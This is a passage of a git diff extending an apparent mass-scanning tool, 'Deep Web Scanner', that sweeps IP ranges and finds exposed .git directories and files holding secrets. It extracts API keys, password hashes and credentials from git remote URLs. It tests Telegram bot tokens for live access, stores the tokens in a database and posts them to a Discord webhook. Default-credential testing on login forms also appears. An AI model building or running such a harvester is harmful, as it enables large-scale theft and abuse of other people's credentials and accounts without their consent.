+        server_type = 'jboss'
+    elif 'coldfusion' in server_lower:
+        server_type = 'coldfusion'
 
     if not server_type or server_type not in CRITICAL_VULNS:
         return []
@@ -194,13 +538,38 @@ def check_vulnerabilities(server_header: str) -> List[Dict[str, str]]:
     return vulnerabilities
 
 def scan_file_for_secrets(url: str, filename: str) -> Optional[Dict[str, Any]]:
-    """Scan a file for sensitive information like API keys, tokens, etc."""
+    """Scan a file for sensitive information using PRE-COMPILED regex patterns for performance."""
     try:
         # Only scan text-based files
         text_extensions = ['.js', '.py', '.php', '.txt', '.log', '.conf', '.cfg',
-                          '.json', '.xml', '.yml', '.yaml', '.env', '.config', '.ini']
+                          '.json', '.xml', '.yml', '.yaml', '.env', '.config', '.ini',
+                          '.properties', '.toml', '.sh', '.bash', '.zsh', '.bat', '.ps1',
+                          '.vbs', '.sql', '.htpasswd', '.htaccess']
 
         if not any(filename.lower().endswith(ext) for ext in text_extensions):
+            return None
+
+        # Skip files that are unlikely to contain real secrets (generated/lock files)
+        skip_files = [
+            'package-lock.json',
+            'yarn.lock',
+            'pnpm-lock.yaml',
+            'composer.lock',
+            'Gemfile.lock',
+            'Cargo.lock',
+            'poetry.lock',
+            'Pipfile.lock',
+            'packages.lock.json',
+            'npm-shrinkwrap.json',
+            '.min.js',
+            '.bundle.js',
+            'vendor.js',
+            'vendors.js',
+            'chunk-vendors.js',
+        ]
+
+        filename_lower = filename.lower()
+        if any(skip_file in filename_lower for skip_file in skip_files):
             return None
 
         # Skip large files to avoid memory issues
@@ -217,208 +586,97 @@ def scan_file_for_secrets(url: str, filename: str) -> Optional[Dict[str, Any]]:
         content = response.text
         findings = []
 
-        # Telegram Bot Token pattern: looks like 123456789:ABCdefGhIJKlmNoPQRsTUVwxyZ
-        telegram_pattern = r'\d{8,10}:[A-Za-z0-9_-]{35}'
-        telegram_matches = re.findall(telegram_pattern, content)
+        # Telegram Bot Token (using pre-compiled pattern)
+        telegram_matches = COMPILED_TELEGRAM_PATTERN.findall(content)
         for match in telegram_matches:
             findings.append({
                 'type': 'telegram_bot_token',
                 'value': match,
-                'severity': 'CRITICAL'
+                'severity': 'CRITICAL',
+                'source_url': url
             })
 
-        # Generic API key patterns with proper validation
-        api_patterns = {
-            # AWS
-            'aws_access_key': r'AKIA[0-9A-Z]{16}',
-
-            # GitHub
-            'github_token': r'ghp_[0-9a-zA-Z]{36}',
-            'github_oauth': r'gho_[0-9a-zA-Z]{36}',
-            'github_app_token': r'(ghu|ghs)_[0-9a-zA-Z]{36}',
-            'github_refresh_token': r'ghr_[0-9a-zA-Z]{36}',
-
-            # Slack
-            'slack_token': r'xox[baprs]-[0-9]{10,12}-[0-9]{10,12}-[0-9a-zA-Z]{24,32}',
-            'slack_webhook': r'https://hooks\.slack\.com/services/T[a-zA-Z0-9_]+/B[a-zA-Z0-9_]+/[a-zA-Z0-9_]+',
-
-            # Stripe - Enhanced patterns
-            'stripe_secret_key': r'sk_(live|test)_[0-9a-zA-Z]{24,}',
-            'stripe_publishable_key': r'pk_(live|test)_[0-9a-zA-Z]{24,}',
-            'stripe_restricted_key': r'rk_(live|test)_[0-9a-zA-Z]{24,}',
-
-            # Google
-            'google_api': r'AIza[0-9A-Za-z\-_]{35}',
-            'gcp_service_account': r'"type"\s*:\s*"service_account"',
-
-            # Discord
-            'discord_token': r'[MN][A-Za-z\d]{23}\.[\w-]{6}\.[\w-]{27}',
-            'discord_webhook': r'discord(?:app)?\.com/api/webhooks/\d+/[A-Za-z0-9_-]+',
-
-            # Private Keys
-            'private_key': r'-----BEGIN (?:RSA |EC |DSA |OPENSSH )?PRIVATE KEY-----',
-
-            # AI/LLM API Keys
-            'openai_api_key': r'sk-[a-zA-Z0-9]{20}T3BlbkFJ[a-zA-Z0-9]{20}',
-            'openai_project_key': r'sk-proj-[a-zA-Z0-9_-]{80,}',
-            'anthropic_api_key': r'sk-ant-[a-zA-Z0-9_-]{40,}',
-            'huggingface_token': r'hf_[a-zA-Z0-9]{34}',
-            'replicate_token': r'r8_[a-zA-Z0-9]{40}',
-
-            # Cloud Providers
-            'azure_storage_key': r'[a-zA-Z0-9+/]{86}==',
-            'digitalocean_token': r'dop_v1_[a-f0-9]{64}',
-            'linode_token': r'[a-f0-9]{64}',
-
-            # Payment Processors
-            'paypal_client_id': r'A[a-zA-Z0-9_-]{79}',
-            'square_access_token': r'sq0atp-[a-zA-Z0-9_-]{22}',
-            'square_application': r'sq0idp-[a-zA-Z0-9_-]{22}',
-
-            # E-commerce
-            'shopify_api_key': r'shpat_[a-fA-F0-9]{32}',
-            'shopify_shared_secret': r'shpss_[a-fA-F0-9]{32}',
-            'shopify_access_token': r'shpca_[a-fA-F0-9]{32}',
-
-            # Social Media
-            'facebook_access_token': r'EAA[a-zA-Z0-9]+',
-            'twitter_bearer': r'AAAAAAAAAAAAAAAAAAA[a-zA-Z0-9%]+',
-            'twitch_oauth': r'oauth:[a-z0-9]{30}',
-            'instagram_access_token': r'IGQV[a-zA-Z0-9_-]+',
-
-            # Communication
-            'twilio_api': r'SK[0-9a-fA-F]{32}',
-            'twilio_auth_token': r'[a-f0-9]{32}',
-            'sendgrid_api': r'SG\.[0-9A-Za-z\-_]{22}\.[0-9A-Za-z\-_]{43}',
-            'mailchimp_api': r'[a-f0-9]{32}-us\d{1,2}',
-            'mailgun_api': r'key-[0-9a-zA-Z]{32}',
-
-            # Package Managers
-            'npm_token': r'npm_[a-zA-Z0-9]{36}',
-            'pypi_token': r'pypi-[a-zA-Z0-9_-]{50,}',
-            'rubygems_token': r'rubygems_[a-f0-9]{48}',
-
-            # Other Services
-            'heroku_api': r'[h|H][e|E][r|R][o|O][k|K][u|U].*[0-9A-F]{8}-[0-9A-F]{4}-[0-9A-F]{4}-[0-9A-F]{4}-[0-9A-F]{12}',
-            'jwt_token': r'eyJ[A-Za-z0-9-_=]+\.eyJ[A-Za-z0-9-_=]+\.[A-Za-z0-9-_.+/=]+',
-            'basic_auth': r'Basic [A-Za-z0-9+/=]{20,}',
-            'bearer_token': r'Bearer [A-Za-z0-9_-]{20,}',
-            'algolia_api': r'[a-f0-9]{32}',
-            'firebase_api': r'AAAA[a-zA-Z0-9_-]{7}:[a-zA-Z0-9_-]{140}',
-        }
-
-        # AWS Secret Key - more specific pattern (must be preceded by context)
-        aws_secret_pattern = r'(?i)(aws.{0,20}secret.{0,20}key.{0,20}[=:]\s*["\']?)([A-Za-z0-9/+=]{40})(["\']?)'
-        aws_secret_matches = re.findall(aws_secret_pattern, content)
+        # AWS Secret Key (using pre-compiled pattern with context)
+        aws_secret_matches = COMPILED_AWS_SECRET_PATTERN.findall(content)
         for match in aws_secret_matches:
-            # match[1] is the actual key
             findings.append({
                 'type': 'aws_secret_key',
                 'value': match[1],
-                'severity': 'CRITICAL'
+                'severity': 'CRITICAL',
+                'source_url': url
             })
 
-        for key_type, pattern in api_patterns.items():
-            matches = re.findall(pattern, content)
+        # Scan using all pre-compiled API patterns
+        for key_type, compiled_pattern in COMPILED_API_PATTERNS.items():
+            matches = compiled_pattern.findall(content)
             for match in matches:
+                # Handle tuple matches from patterns with groups
+                value = match[0] if isinstance(match, tuple) else match
+
                 # Additional validation for certain key types
                 if key_type == 'jwt_token':
-                    # Skip very short JWT tokens (likely not real)
-                    if len(match) < 50:
+                    if len(value) < 50:
                         continue
 
                 findings.append({
                     'type': key_type,
-                    'value': match[:50] + '...' if len(match) > 50 else match,
-                    'severity': 'CRITICAL' if 'private_key' in key_type or 'secret' in key_type else 'HIGH'
+                    'value': value[:50] + '...' if len(value) > 50 else value,
+                    'severity': 'CRITICAL' if 'private_key' in key_type or 'secret' in key_type else 'HIGH',
+                    'source_url': url
                 })
 
-        # Database connection strings
-        db_patterns = [
-            r'mysql://[^:]+:[^@]+@[^/]+',
-            r'postgresql://[^:]+:[^@]+@[^/]+',
-            r'mongodb://[^:]+:[^@]+@[^/]+',
-            r'redis://[^:]+:[^@]+@[^/]+',
-        ]
-
-        for pattern in db_patterns:
-            matches = re.findall(pattern, content)
+        # Database connection strings (using pre-compiled patterns)
+        for compiled_pattern in COMPILED_DB_PATTERNS:
+            matches = compiled_pattern.findall(content)
             for match in matches:
                 findings.append({
                     'type': 'database_connection_string',
                     'value': match[:50] + '...' if len(match) > 50 else match,
-                    'severity': 'HIGH'
+                    'severity': 'HIGH',
+                    'source_url': url
                 })
 
-        # Email addresses (for context)
-        email_pattern = r'[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}'
-        emails = re.findall(email_pattern, content)
-        if len(emails) > 5:  # Only report if many emails found
+        # Email addresses (using pre-compiled pattern)
+        emails = COMPILED_EMAIL_PATTERN.findall(content)
+        if len(emails) > 5:
             findings.append({
                 'type': 'email_addresses',
                 'value': f'{len(emails)} email addresses found',
-                'severity': 'LOW'
+                'severity': 'LOW',
+                'source_url': url
             })
 
-        # Password hash patterns
-        password_hash_patterns = {
-            'bcrypt_hash': r'\$2[aby]?\$\d{1,2}\$[./A-Za-z0-9]{53}',
-            'md5_crypt_hash': r'\$1\$[./A-Za-z0-9]{8}\$[./A-Za-z0-9]{22}',
-            'sha256_crypt_hash': r'\$5\$[./A-Za-z0-9]{16}\$[./A-Za-z0-9]{43}',
-            'sha512_crypt_hash': r'\$6\$[./A-Za-z0-9]{16}\$[./A-Za-z0-9]{86}',
-            'mysql_hash': r'\*[A-F0-9]{40}',
-            'ntlm_hash': r'\b[A-Fa-f0-9]{32}:[A-Fa-f0-9]{32}\b',
-            'argon2_hash': r'\$argon2(i|d|id)\$v=\d+\$m=\d+,t=\d+,p=\d+\$[A-Za-z0-9+/]+\$[A-Za-z0-9+/]+',
-            'scrypt_hash': r'\$scrypt\$[A-Za-z0-9+/=]+',
-            'phpass_hash': r'\$P\$[./A-Za-z0-9]{31}',
-            'django_pbkdf2': r'pbkdf2_sha256\$\d+\$[A-Za-z0-9+/]+\$[A-Za-z0-9+/=]+',
-            'laravel_hash': r'\$2y\$\d{1,2}\$[./A-Za-z0-9]{53}',
-        }
-
-        for hash_type, pattern in password_hash_patterns.items():
-            matches = re.findall(pattern, content)
+        # Password hash patterns (using pre-compiled patterns)
+        for hash_type, compiled_pattern in COMPILED_HASH_PATTERNS.items():
+            matches = compiled_pattern.findall(content)
             if matches:
-                # Deduplicate matches
                 unique_matches = list(set(matches))
-                for match in unique_matches[:10]:  # Limit to first 10 unique hashes
+                for match in unique_matches[:10]:
+                    value = match[0] if isinstance(match, tuple) else match
                     findings.append({
                         'type': hash_type,
-                        'value': match if len(match) <= 60 else match[:60] + '...',
-                        'severity': 'HIGH'
+                        'value': value if len(value) <= 60 else value[:60] + '...',
+                        'severity': 'HIGH',
+                        'source_url': url
                     })
 
-        # Standalone hash patterns (MD5, SHA1, SHA256, SHA512) - only report if multiple found in password context
-        standalone_hash_context = r'(?i)(password|passwd|hash|secret|credential|auth)[^a-zA-Z0-9]*[:=][^a-zA-Z0-9]*'
+        # Standalone hashes with context - find context first, then look for hashes nearby
+        context_matches = list(COMPILED_STANDALONE_HASH_CONTEXT.finditer(content))
+        for ctx_match in context_matches[:20]:  # Limit context searches
+            # Look for hashes within 100 chars after the context
+            search_area = content[ctx_match.end():ctx_match.end() + 100]
 
-        # MD5 hashes (32 hex chars) - look for context
-        md5_pattern = standalone_hash_context + r'([a-f0-9]{32})\b'
-        md5_matches = re.findall(md5_pattern, content, re.IGNORECASE)
-        for match in md5_matches[:5]:
-            findings.append({
-                'type': 'md5_hash',
-                'value': match[1] if isinstance(match, tuple) else match,
-                'severity': 'HIGH'
-            })
+            md5_matches = COMPILED_MD5_PATTERN.findall(search_area)
+            for match in md5_matches[:2]:
+                findings.append({'type': 'md5_hash', 'value': match, 'severity': 'HIGH', 'source_url': url})
 
-        # SHA1 hashes (40 hex chars) - look for context
-        sha1_pattern = standalone_hash_context + r'([a-f0-9]{40})\b'
-        sha1_matches = re.findall(sha1_pattern, content, re.IGNORECASE)
-        for match in sha1_matches[:5]:
-            findings.append({
-                'type': 'sha1_hash',
-                'value': match[1] if isinstance(match, tuple) else match,
-                'severity': 'HIGH'
-            })
+            sha1_matches = COMPILED_SHA1_PATTERN.findall(search_area)
+            for match in sha1_matches[:2]:
+                findings.append({'type': 'sha1_hash', 'value': match, 'severity': 'HIGH', 'source_url': url})
 
-        # SHA256 hashes (64 hex chars) - look for context
-        sha256_pattern = standalone_hash_context + r'([a-f0-9]{64})\b'
-        sha256_matches = re.findall(sha256_pattern, content, re.IGNORECASE)
-        for match in sha256_matches[:5]:
-            findings.append({
-                'type': 'sha256_hash',
-                'value': match[1] if isinstance(match, tuple) else match,
-                'severity': 'HIGH'
-            })
+            sha256_matches = COMPILED_SHA256_PATTERN.findall(search_area)
+            for match in sha256_matches[:2]:
+                findings.append({'type': 'sha256_hash', 'value': match, 'severity': 'HIGH', 'source_url': url})
 
         if findings:
             return {
@@ -429,6 +687,217 @@ def scan_file_for_secrets(url: str, filename: str) -> Optional[Dict[str, Any]]:
             }
 
         return None
+
+    except Exception as e:
+        return None
+
+
+def check_git_exposure(base_url: str) -> Optional[Dict[str, Any]]:
+    """
+    Check for exposed .git directories which can leak source code and credentials.
+    This is a CRITICAL vulnerability as it can expose entire repositories.
+    """
+    try:
+        git_findings = {
+            'exposed': False,
+            'accessible_paths': [],
+            'branch': None,
+            'remote_url': None,
+            'potential_secrets': [],
+            'severity': 'CRITICAL',
+            'description': 'Exposed .git directory - source code and credentials may be downloadable'
+        }
+
+        session = requests.Session()
+        session.headers['User-Agent'] = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
+        session.verify = False
+
+        # First, check if .git/HEAD exists (most reliable indicator)
+        head_url = urljoin(base_url, '/.git/HEAD')
+        try:
+            response = session.get(head_url, timeout=5, allow_redirects=False)
+            if response.status_code == 200:
+                content = response.text.strip()
+                # Valid .git/HEAD contains "ref: refs/heads/<branch>" or a commit hash
+                if content.startswith('ref: refs/heads/') or (len(content) == 40 and all(c in '0123456789abcdef' for c in content)):
+                    git_findings['exposed'] = True
+                    git_findings['accessible_paths'].append('/.git/HEAD')
+
+                    # Extract branch name
+                    if content.startswith('ref: refs/heads/'):
+                        git_findings['branch'] = content.replace('ref: refs/heads/', '')
+                    else:
+                        git_findings['branch'] = f'detached HEAD at {content[:8]}'
+
+                    print(f"[GIT EXPOSURE] Found exposed .git at {base_url}")
+                    print(f"               Branch: {git_findings['branch']}")
+        except:
+            pass
+
+        # If HEAD wasn't accessible, try other paths
+        if not git_findings['exposed']:
+            for path in GIT_EXPOSURE_PATHS[1:5]:  # Check a few more paths
+                try:
+                    test_url = urljoin(base_url, path)
+                    response = session.get(test_url, timeout=3, allow_redirects=False)
+                    if response.status_code == 200 and len(response.content) > 0:
+                        git_findings['exposed'] = True
+                        git_findings['accessible_paths'].append(path)
+                        print(f"[GIT EXPOSURE] Found accessible {path} at {base_url}")
+                        break
+                except:
+                    continue
+
+        # If .git is exposed, gather more information
+        if git_findings['exposed']:
+            # Check for config file (may contain remote URLs with credentials)
+            config_url = urljoin(base_url, '/.git/config')
+            try:
+                response = session.get(config_url, timeout=5, allow_redirects=False)
+                if response.status_code == 200:
+                    config_content = response.text
+                    git_findings['accessible_paths'].append('/.git/config')
+
+                    # Extract remote URL
+                    import re
+                    remote_match = re.search(r'url\s*=\s*(.+)', config_content)
+                    if remote_match:
+                        remote_url = remote_match.group(1).strip()
+                        git_findings['remote_url'] = remote_url
+                        print(f"               Remote: {remote_url}")
+
+                        # Check for embedded credentials in URL
+                        if '@' in remote_url and '://' in remote_url:
+                            # URL format: https://user:pass@host/repo
+                            cred_match = re.search(r'://([^:]+):([^@]+)@', remote_url)
+                            if cred_match:
+                                git_findings['potential_secrets'].append({
+                                    'type': 'git_credentials',
+                                    'value': f"User: {cred_match.group(1)}, Pass: {cred_match.group(2)[:4]}***",
+                                    'severity': 'CRITICAL'
+                                })
+                                print(f"               [CRITICAL] Credentials found in remote URL!")
+            except:
+                pass
+
+            # Check for commit history
+            logs_url = urljoin(base_url, '/.git/logs/HEAD')
+            try:
+                response = session.get(logs_url, timeout=5, allow_redirects=False)
+                if response.status_code == 200:
+                    git_findings['accessible_paths'].append('/.git/logs/HEAD')
+                    # Count commits
+                    commits = response.text.strip().split('\n')
+                    git_findings['commit_count'] = len(commits)
+                    print(f"               Commits accessible: ~{len(commits)}")
+            except:
+                pass
+
+            # Check if index file is accessible (can be used to dump entire repo)
+            index_url = urljoin(base_url, '/.git/index')
+            try:
+                response = session.get(index_url, timeout=5, allow_redirects=False)
+                if response.status_code == 200 and len(response.content) > 12:
+                    # Git index starts with "DIRC" magic bytes
+                    if response.content[:4] == b'DIRC':
+                        git_findings['accessible_paths'].append('/.git/index')
+                        git_findings['index_accessible'] = True
+                        print(f"               [CRITICAL] Git index accessible - full repo dump possible!")
+            except:
+                pass
+
+            # Check for packed refs (branch/tag information)
+            packed_refs_url = urljoin(base_url, '/.git/packed-refs')
+            try:
+                response = session.get(packed_refs_url, timeout=5, allow_redirects=False)
+                if response.status_code == 200 and '# pack-refs' in response.text:
+                    git_findings['accessible_paths'].append('/.git/packed-refs')
+                    # Extract branch/tag names
+                    refs = re.findall(r'refs/(heads|tags)/(\S+)', response.text)
+                    git_findings['branches_tags'] = [f"{t}/{n}" for t, n in refs[:10]]
+            except:
+                pass
+
+            return git_findings
+
+        return None
+
+    except Exception as e:
+        print(f"[ERROR] Git exposure check failed for {base_url}: {e}")
+        return None
+
+
+async def async_check_git_exposure(session: aiohttp.ClientSession, base_url: str) -> Optional[Dict[str, Any]]:
+    """
+    Async version of git exposure check for better performance in async scanning.
+    """
+    try:
+        git_findings = {
+            'exposed': False,
+            'accessible_paths': [],
+            'branch': None,
+            'remote_url': None,
+            'potential_secrets': [],
+            'severity': 'CRITICAL',
+            'description': 'Exposed .git directory - source code and credentials may be downloadable'
+        }
+
+        # Check .git/HEAD first
+        head_url = urljoin(base_url, '/.git/HEAD')
+        try:
+            async with session.get(head_url, timeout=aiohttp.ClientTimeout(total=5), allow_redirects=False) as response:
+                if response.status == 200:
+                    content = (await response.text()).strip()
+                    if content.startswith('ref: refs/heads/') or (len(content) == 40 and all(c in '0123456789abcdef' for c in content)):
+                        git_findings['exposed'] = True
+                        git_findings['accessible_paths'].append('/.git/HEAD')
+                        if content.startswith('ref: refs/heads/'):
+                            git_findings['branch'] = content.replace('ref: refs/heads/', '')
+                        print(f"[GIT EXPOSURE] Found exposed .git at {base_url}")
+        except:
+            pass
+
+        if not git_findings['exposed']:
+            return None
+
+        # Check config for credentials
+        config_url = urljoin(base_url, '/.git/config')
+        try:
+            async with session.get(config_url, timeout=aiohttp.ClientTimeout(total=5), allow_redirects=False) as response:
+                if response.status == 200:
+                    config_content = await response.text()
+                    git_findings['accessible_paths'].append('/.git/config')
+
+                    import re
+                    remote_match = re.search(r'url\s*=\s*(.+)', config_content)
+                    if remote_match:
+                        remote_url = remote_match.group(1).strip()
+                        git_findings['remote_url'] = remote_url
+
+                        if '@' in remote_url and '://' in remote_url:
+                            cred_match = re.search(r'://([^:]+):([^@]+)@', remote_url)
+                            if cred_match:
+                                git_findings['potential_secrets'].append({
+                                    'type': 'git_credentials',
+                                    'value': f"User: {cred_match.group(1)}",
+                                    'severity': 'CRITICAL'
+                                })
+        except:
+            pass
+
+        # Check index
+        index_url = urljoin(base_url, '/.git/index')
+        try:
+            async with session.get(index_url, timeout=aiohttp.ClientTimeout(total=5), allow_redirects=False) as response:
+                if response.status == 200:
+                    content = await response.read()
+                    if len(content) > 12 and content[:4] == b'DIRC':
+                        git_findings['accessible_paths'].append('/.git/index')
+                        git_findings['index_accessible'] = True
+        except:
+            pass
+
+        return git_findings
 
     except Exception as e:
         return None
@@ -516,6 +985,142 @@ def auto_ingest_api_keys(secrets: Dict[str, Any], source_url: str):
                 print(f"[API KEY] {key_type} key validity unknown: {test_result.get('error')}")
         except Exception as e:
             print(f"[API KEY] Error testing {key_type} key: {e}")
+
+
+# Hash types that should be auto-ingested
+INGESTABLE_HASH_TYPES = {
+    # Unix crypt hashes - HIGH VALUE
+    'sha512_crypt_hash': 'SHA-512 Crypt',
+    'sha256_crypt_hash': 'SHA-256 Crypt',
+    'md5_crypt_hash': 'MD5 Crypt',
+    'blowfish_crypt_hash': 'Blowfish Crypt',
+    'yescrypt_hash': 'Yescrypt',
+
+    # Modern hashes
+    'bcrypt_hash': 'Bcrypt',
+    'argon2_hash': 'Argon2',
+    'scrypt_hash': 'Scrypt',
+
+    # Database hashes
+    'mysql_hash': 'MySQL',
+    'mssql_hash': 'MSSQL',
+    'postgres_md5_hash': 'PostgreSQL MD5',
+
+    # Windows hashes
+    'ntlm_hash': 'NTLM',
+    'ntlm_only_hash': 'NTLM',
+
+    # Framework hashes
+    'phpass_hash': 'phpass/WordPress',
+    'drupal_hash': 'Drupal',
+    'django_pbkdf2': 'Django PBKDF2',
+    'laravel_hash': 'Laravel',
+    'apr1_hash': 'APR1/Apache',
+}
+
+
+def auto_ingest_password_hashes(secrets: Dict[str, Any], source_url: str):
+    """Automatically ingest found password hashes into the database"""
+    if not secrets or not secrets.get('findings'):
+        return
+
+    for secret in secrets['findings']:
+        secret_type = secret.get('type', '')
+        secret_value = secret.get('value', '')
+
+        # Skip if not a hash type we want to ingest
+        if secret_type not in INGESTABLE_HASH_TYPES:
+            continue
+
+        # Skip truncated values (contain '...')
+        if '...' in secret_value:
+            continue
+
+        # Skip if value is too short
+        if len(secret_value) < 10:
+            continue
+
+        hash_type = secret_type
+        hash_display = INGESTABLE_HASH_TYPES[secret_type]
+
+        # Try to extract username if present in the source (e.g., from /etc/shadow format)
+        username = None
+
+        # Save to database
+        saved = db.save_password_hash(
+            hash_type=hash_type,
+            hash_value=secret_value,
+            username=username,
+            source='scanner',
+            found_at=source_url,
+            notes=f"Auto-discovered {hash_display} hash during scan"
+        )
+
+        if saved:
+            print(f"[HASH] Saved {hash_display} hash from {source_url}")
+        # Note: If not saved, it likely already exists (duplicate)
+
+
+def auto_ingest_telegram_tokens(secrets: Dict[str, Any], source_url: str):
+    """Automatically ingest found Telegram bot tokens, validate them, and store"""
+    if not secrets or not secrets.get('findings'):
+        return
+
+    for secret in secrets['findings']:
+        secret_type = secret.get('type', '')
+        secret_value = secret.get('value', '')
+
+        # Only process telegram bot tokens
+        if secret_type != 'telegram_bot_token':
+            continue
+
+        # Skip truncated values
+        if '...' in secret_value:
+            continue
+
+        # Validate token format
+        if not telegram_manager.validate_token_format(secret_value):
+            print(f"[TELEGRAM] Invalid token format: {secret_value[:20]}...")
+            continue
+
+        print(f"[TELEGRAM] Testing token from {source_url}...")
+
+        # Test if token is valid
+        test_result = telegram_manager.test_token(secret_value)
+        if not test_result.get('valid'):
+            print(f"[TELEGRAM] Token invalid: {test_result.get('error', 'Unknown error')}")
+            continue
+
+        # Check capabilities
+        capabilities = telegram_manager.check_capabilities(secret_value)
+
+        # Save to database
+        bot_info = test_result.get('bot_info', {})
+        saved = db.save_telegram_token(secret_value, bot_info, capabilities)
+
+        if saved:
+            bot_username = bot_info.get('username', 'Unknown')
+            print(f"[TELEGRAM] Saved valid token for @{bot_username} from {source_url}")
+
+            # Send Discord notification about found bot
+            if DISCORD_WEBHOOK_URL:
+                try:
+                    embed = {
+                        "title": "Telegram Bot Token Found!",
+                        "description": f"**Source:** [{source_url}]({source_url})",
+                        "color": 5814783,  # Blue
+                        "timestamp": datetime.utcnow().isoformat(),
+                        "fields": [
+                            {"name": "Bot Username", "value": f"@{bot_username}", "inline": True},
+                            {"name": "Bot ID", "value": str(bot_info.get('id', 'N/A')), "inline": True},
+                            {"name": "Can Read Messages", "value": str(capabilities.get('can_read_messages', False)), "inline": True},
+                            {"name": "Can Get Updates", "value": str(capabilities.get('can_get_updates', False)), "inline": True},
+                        ]
+                    }
+                    payload = {"username": "Deep Web Scanner", "embeds": [embed]}
+                    requests.post(DISCORD_WEBHOOK_URL, json=payload, timeout=5)
+                except:
+                    pass
 
 
 def test_default_credentials(url: str, soup: BeautifulSoup) -> Optional[Dict[str, Any]]:
@@ -800,8 +1405,9 @@ class DirectoryCrawler:
                         'parent_directory': url
                     }
 
-                    # Scan source code and config files for secrets
-                    if category in ['source_code', 'config']:
+                    # Scan source code, config, and shell script files for secrets
+                    # Note: 'malicious' category includes .sh, .bat, .ps1 files which often contain secrets
+                    if category in ['source_code', 'config', 'malicious', 'credentials', 'backup']:
                         print(f"[SECRETS] Scanning {file_info['name']} for secrets...")
                         secrets = scan_file_for_secrets(file_info['url'], file_info['name'])
                         if secrets:
@@ -813,6 +1419,12 @@ class DirectoryCrawler:
 
                             # Auto-ingest API keys and test them
                             auto_ingest_api_keys(secrets, file_info['url'])
+
+                            # Auto-ingest password hashes
+                            auto_ingest_password_hashes(secrets, file_info['url'])
+
+                            # Auto-ingest Telegram bot tokens
+                            auto_ingest_telegram_tokens(secrets, file_info['url'])
 
                     local_findings.append(finding)
                     self.findings.append(finding)
@@ -892,11 +1504,14 @@ def send_discord_notification(findings: List[Dict[str, Any]], url: str, vulnerab
             secrets_data = finding.get('secrets', {})
             if isinstance(secrets_data, dict) and secrets_data.get('findings'):
                 for secret in secrets_data['findings']:
+                    # Get the source URL from the secret itself, or fall back to the file URL
+                    secret_url = secret.get('source_url') or finding.get('url') or secrets_data.get('url', '')
                     all_secrets.append({
                         'type': secret.get('type', 'unknown'),
                         'value': secret.get('value', '')[:40] + '...' if len(secret.get('value', '')) > 40 else secret.get('value', ''),
                         'severity': secret.get('severity', 'HIGH'),
-                        'file': finding.get('filename', 'unknown')
+                        'file': finding.get('filename', 'unknown'),
+                        'url': secret_url
                     })
 
     # Add API keys/secrets field if any found
@@ -909,14 +1524,22 @@ def send_discord_notification(findings: List[Dict[str, Any]], url: str, vulnerab
         if critical_secrets:
             secrets_text += "**CRITICAL:**\n"
             for s in critical_secrets[:5]:
-                secrets_text += f"* `{s['type']}`: `{s['value']}` (in {s['file']})\n"
+                # Include clickable URL if available
+                if s.get('url'):
+                    secrets_text += f"* `{s['type']}`: `{s['value']}` ([{s['file']}]({s['url']}))\n"
+                else:
+                    secrets_text += f"* `{s['type']}`: `{s['value']}` (in {s['file']})\n"
             if len(critical_secrets) > 5:
                 secrets_text += f"... and {len(critical_secrets) - 5} more critical\n"
 
         if high_secrets:
             secrets_text += "\n**HIGH:**\n"
             for s in high_secrets[:5]:
-                secrets_text += f"* `{s['type']}`: `{s['value']}` (in {s['file']})\n"
+                # Include clickable URL if available
+                if s.get('url'):
+                    secrets_text += f"* `{s['type']}`: `{s['value']}` ([{s['file']}]({s['url']}))\n"
+                else:
+                    secrets_text += f"* `{s['type']}`: `{s['value']}` (in {s['file']})\n"
             if len(high_secrets) > 5:
                 secrets_text += f"... and {len(high_secrets) - 5} more high severity\n"
 
@@ -1077,6 +1700,21 @@ class DeepWebScanner:
                 for v in vulns:
                     print(f"       [{v['severity']}] {v['cve']}: {v['description']}")
 
+            # Check for exposed .git directory (CRITICAL vulnerability)
+            git_exposure = check_git_exposure(url)
+            if git_exposure and git_exposure.get('exposed'):
+                result['git_exposure'] = git_exposure
+                result['has_git_exposure'] = True
+                category = 'git_exposure'  # Override category for critical finding
+
+                # Add git secrets to findings
+                if git_exposure.get('potential_secrets'):
+                    if 'secrets' not in result:
+                        result['secrets'] = {'total_secrets': 0, 'findings': []}
+                        result['has_secrets'] = True
+                    result['secrets']['findings'].extend(git_exposure['potential_secrets'])
+                    result['secrets']['total_secrets'] += len(git_exposure['potential_secrets'])
+
             # Test default credentials if login form is present AND testing is enabled
             if has_login and self.test_credentials:
                 print(f"[LOGIN] Testing default credentials on {url}...")
@@ -1145,11 +1783,12 @@ class DeepWebScanner:
                     print(f"[SCREENSHOT] Failed to capture screenshot")
 
                 self.stats['directory_listings'] += 1
-            
+
             has_vulns = len(vulns) > 0
             has_login = result['has_login']
-            is_interesting = has_vulns or has_login or is_dir_listing
-            
+            has_git = result.get('has_git_exposure', False)
+            is_interesting = has_vulns or has_login or is_dir_listing or has_git
+
             if not is_interesting:
                 return None
             
@@ -1278,3 +1917,333 @@ class DeepWebScanner:
     def stop(self):
         self.running = False
         print("[STOP] Scan stopped")
+
+
+# ============================================================================
+# ASYNC SCANNER - High-performance async scanning using aiohttp
+# ============================================================================
+
+class AsyncDeepWebScanner:
+    """
+    High-performance async scanner using aiohttp for concurrent HTTP requests.
+    This can scan 5-10x faster than the synchronous version.
+    """
+
+    def __init__(self, ports=None, callback=None, test_credentials=False, max_concurrent=200):
+        self.results = []
+        self.stats = {
+            'total_scanned': 0,
+            'webservers_found': 0,
+            'directory_listings': 0,
+            'interesting_findings': 0,
+            'git_exposures': 0,
+            'current_ip_range': None,
+            'current_ip': None
+        }
+        self.ports = ports or [80, 443, 3000, 3128, 5000, 8080, 8081, 8443, 4434]
+        self.callback = callback
+        self.test_credentials = test_credentials
+        self.max_concurrent = max_concurrent
+        self.running = False
+        self.semaphore = None
+
+    async def check_port_async(self, ip: str, port: int) -> bool:
+        """Async port check using asyncio"""
+        try:
+            future = asyncio.open_connection(ip, port)
+            reader, writer = await asyncio.wait_for(future, timeout=1.0)
+            writer.close()
+            await writer.wait_closed()
+            return True
+        except:
+            return False
+
+    async def check_website_async(self, session: aiohttp.ClientSession, ip: str, port: int) -> Optional[Dict[str, Any]]:
+        """Async version of website checking"""
+        try:
+            protocol = 'https' if port in [443, 8443, 4434] else 'http'
+            url = f"{protocol}://{ip}" if port in [80, 443] else f"{protocol}://{ip}:{port}"
+
+            timeout = aiohttp.ClientTimeout(total=15)
+
+            # HEAD request first to check content type
+            try:
+                async with session.head(url, timeout=timeout, allow_redirects=True, ssl=False) as head_response:
